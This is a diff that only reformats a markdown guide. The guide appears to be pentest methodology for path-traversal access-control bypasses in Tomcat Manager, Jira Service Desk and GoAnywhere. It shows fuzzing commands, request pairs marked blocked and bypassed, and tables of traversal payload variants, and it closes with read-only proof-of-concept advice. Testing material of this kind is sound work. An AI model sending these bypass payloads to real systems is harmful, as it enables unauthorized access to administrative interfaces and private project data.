@@ -67,6 +67,7 @@ ffuf -u https://target.example.com/FUZZ -w tomcat-paths.txt
 ```
 
 Wordlist (`tomcat-paths.txt`):
+
 ```
 manager/html
 manager/status
@@ -78,6 +79,7 @@ examples/servlets/
 ### Example Requests
 
 **Blocked:**
+
 ```http
 GET /manager/html HTTP/1.1
 Host: target.example.com
@@ -86,6 +88,7 @@ HTTP/1.1 403 Forbidden
 ```
 
 **Bypassed:**
+
 ```http
 GET /manager/..;/html HTTP/1.1
 Host: target.example.com
@@ -97,7 +100,7 @@ Content-Type: text/html;charset=UTF-8
 ### Payload Variants
 
 | Payload | Notes |
-|---------|-------|
+| --------- | ------- |
 | `/manager/..;/` | Primary |
 | `/manager;/..;/` | Semicolon in leading segment |
 | `/servlet/..;/manager/html` | Alt entry via servlet path |
@@ -160,6 +163,7 @@ Cookie: [customer portal session cookie]
 ```
 
 Semicolon variant:
+
 ```http
 GET /servicedesk/customer/..;/..;/secure/BrowseProjects.jspa HTTP/1.1
 Host: target.example.com
@@ -175,6 +179,7 @@ Cookie: [customer portal session cookie]
 ```
 
 XML fallback:
+
 ```http
 GET /servicedesk/customer/../../sr/jira.issueviews:searchrequest-xml/temp/SearchRequest.xml?jqlQuery=text+%7E+%22%22 HTTP/1.1
 Host: target.example.com
@@ -184,6 +189,7 @@ Cookie: [customer portal session cookie]
 ### Example Requests
 
 **Normal:**
+
 ```http
 GET /servicedesk/customer/portal/1 HTTP/1.1
 Host: target.example.com
@@ -194,6 +200,7 @@ HTTP/1.1 200 OK
 ```
 
 **Bypassed:**
+
 ```http
 GET /servicedesk/customer/../../secure/BrowseProjects.jspa HTTP/1.1
 Host: target.example.com
@@ -206,7 +213,7 @@ HTTP/1.1 200 OK
 ### Path Traversal Encoding Variants
 
 | Variant | Encoding |
-|---------|----------|
+| --------- | ---------- |
 | `../../` | Plain (primary) |
 | `..;/..;/` | Semicolon path-parameter (Tomcat-specific) |
 | `%2e%2e%2f` | URL-encoded dots |
@@ -270,6 +277,7 @@ Host: target.example.com
 ### Example Requests
 
 **Blocked:**
+
 ```http
 GET /goanywhere/wizard/InitialAccountSetup.xhtml HTTP/1.1
 Host: target.example.com
@@ -279,6 +287,7 @@ Location: /goanywhere/admin/Login.xhtml
 ```
 
 **Bypassed:**
+
 ```http
 GET /goanywhere/a/../wizard/InitialAccountSetup.xhtml HTTP/1.1
 Host: target.example.com
@@ -304,6 +313,7 @@ wc -c baseline_blocked.html bypass_attempt.html
 Status change (403→200, 302→200) + meaningful content = exploitation confirmed.
 
 **Safe POC approach:**
+
 - Tomcat Manager: capture status page (read-only, no WAR deployment)
 - Jira: retrieve Browse Projects (project names; no issue content)
 - JSF/GoAnywhere: retrieve setup viewstate (don't create admin without authorization)
